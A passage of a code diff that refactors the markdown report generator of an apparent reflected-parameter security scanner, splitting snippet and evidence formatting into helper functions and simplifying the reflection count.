       `verify the JWT's signature.\n`;
   }
+  return out;
+}
 
+// A finding with its own probe evidence was found in another response: its matches do not
+// index this body.
+function snippetsSection(param: AnalyzedReflectedParameter, responseBody?: string): string {
   const canonical = toCanonical(param.context) ?? param.context;
+  if (
+    !responseBody ||
+    param.evidence ||
+    canonical === CONTEXT.RESPONSE_HEADER ||
+    canonical === CONTEXT.SSTI
+  ) {
+    return "";
+  }
+  const snippets = buildSnippets(param.matches, responseBody);
+  if (!snippets.length) {
+    return "";
+  }
+  const numbered = snippets.map((snippet, index) => `${index + 1}. ${snippet}\n`);
+  return "\n**Snippets:**\n" + numbered.join("");
+}
+
+function evidenceSection(param: AnalyzedReflectedParameter, responseBody?: string): string {
+  let out = "";
   if (param.cspBypassFor?.length) {
     out += `\n**Allowed by script-src on:** ${param.cspBypassFor.join(", ")}\n`;
   }
   if (param.evidence) {
     out += `\n**Probe response:** \`${escapeMarkdown(param.evidence)}\`\n`;
   }
+  return out + snippetsSection(param, responseBody);
+}
 
-  // A finding with its own probe evidence was found in another response: its matches do not
-  // index this body.
-  if (
-    responseBody &&
-    !param.evidence &&
-    canonical !== CONTEXT.RESPONSE_HEADER &&
-    canonical !== CONTEXT.SSTI
-  ) {
-    const snippets = buildSnippets(param.matches, responseBody);
-    if (snippets.length) {
-      out += `\n**Snippets:**\n`;
-      snippets.forEach((s, i) => {
-        out += `${i + 1}. ${s}\n`;
-      });
-    }
-  }
-
-  return out;
+export function generateReport(param: AnalyzedReflectedParameter, responseBody?: string): string {
+  return (
+    reportHeading(param) +
+    otherContextsLine(param) +
+    reflectedDetails(param) +
+    assessmentQuote(param) +
+    exploitNotes(param) +
+    evidenceSection(param, responseBody)
+  );
 }
 
 export function buildRequestContextLine(ctx: RequestContext): string {
@@ -1269,7 +1466,7 @@ export function buildStructuredDataBlock(params: AnalyzedReflectedParameter[]): 
     severity: p.severity,
     confirmed: p.confirmed,
     chars: reportedChars(p),
-    reflections: p.reflectionCount ?? (Array.isArray(p.matches) ? p.matches.length : 0),
+    reflections: reflectionCount(p),
     gadget: !!p.gadget,
     ...(p.gadget ? { gadgetType: p.gadget } : {}),
     ...(p.variants ? { variants: p.variants } : {}),
